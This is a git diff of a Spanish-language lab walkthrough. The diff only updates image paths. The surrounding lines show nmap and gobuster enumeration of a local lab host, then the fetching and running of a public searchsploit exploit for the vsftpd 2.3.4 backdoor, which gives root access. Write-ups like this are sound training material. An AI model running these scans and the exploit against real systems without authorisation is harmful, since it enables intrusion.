@@ -24,20 +24,20 @@ nmap -p- --open -sS --min-rate 5000 -n -Pn 172.17.0.2 -oN nmap_initial
 nmap -sCV -p21,80 172.17.0.2 -oN nmap_services**
 ```  
 
-![Escaneo inicial con Nmap](./img/Pasted%20image%2020260823130535.png) ![Escaneo de servicios con Nmap](./img/Pasted%20image%2020260823130618.png)
+![Escaneo inicial con Nmap](./_adjuntos/Pasted%20image%2020260823130535.png) ![Escaneo de servicios con Nmap](./_adjuntos/Pasted%20image%2020260823130618.png)
 
 **Puertos abiertos detectados:**  
 -  `21/tcp` - **FTP:** vsftpd 2.3.4  
 - `80/tcp` - **HTTP:** Apache httpd 2.4.58 (Ubuntu)
 
-![[img/Pasted image 20260823130535.png]]
-![[img/Pasted image 20260823130618.png]]
+![[_adjuntos/Pasted image 20260823130535.png]]
+![[_adjuntos/Pasted image 20260823130618.png]]
 ### Enumeración Web  
 Se realizó una búsqueda de directorios y archivos ocultos en el servidor web mediante `gobuster`:
 ```bash  
 gobuster dir -u http://172.17.0.2/ -w /usr/share/wordlists/dirb/common.txt -x php,html,txt -t 40
 ```  
-![Fuzzing web con Gobuster](./img/Pasted%20image%2020260823130710.png)
+![Fuzzing web con Gobuster](./_adjuntos/Pasted%20image%2020260823130710.png)
 No se localizaron recursos adicionales relevantes en el servicio HTTP, dirigiendo el foco de análisis al puerto 21 (FTP).
 
 ---  
@@ -61,14 +61,14 @@ searchsploit -m unix/remote/49757.py
 # Ejecutar el exploit apuntando al objetivo
 python3 49757.py 172.17.0.2
 ```
-  ![Búsqueda en Searchsploit](./img/Pasted%20image%2020260823130057.png)
-![Ejecución del exploit en Python](./img/Pasted%20image%2020260823130140.png)
+  ![Búsqueda en Searchsploit](./_adjuntos/Pasted%20image%2020260823130057.png)
+![Ejecución del exploit en Python](./_adjuntos/Pasted%20image%2020260823130140.png)
 
 ---  
   
 ## 4. Escalada de Privilegios 
   La vulnerabilidad explotada en el servicio `vsftpd 2.3.4` ejecuta la llamada al sistema directamente con la identidad del proceso padre, otorgando acceso inmediato como el usuario máximo del sistema (**root**). No fue necesario realizar una fase de escalada de privilegios posterior.
-![Confirmación de usuario Root](./img/Pasted%20image%2020260823130215.png)
+![Confirmación de usuario Root](./_adjuntos/Pasted%20image%2020260823130215.png)
 
 ---  
 
